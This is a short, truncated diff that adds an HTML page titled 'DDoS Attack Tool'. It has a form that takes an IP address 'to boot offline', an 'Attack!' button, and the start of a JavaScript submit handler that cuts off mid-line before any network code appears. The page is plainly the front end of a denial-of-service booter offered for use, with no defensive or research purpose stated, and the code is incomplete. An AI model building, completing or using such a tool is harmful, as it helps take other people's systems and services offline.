@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>DDoS Attack Tool</title>
+</head>
+<body>
+    <h1>Enter the IP address to boot offline:</h1>
+    <form id="ddos-form">       <input type="text" id="ip-input" placeholder="IP Address">      <button type="submit">Attack!</button>
+    </form>
+
+    <script>
+        document.getElementById('ddos-form').addEventListener('submit', function(event) {
+            event.preventDefault();            var ip = document.getElementById('ip-input').
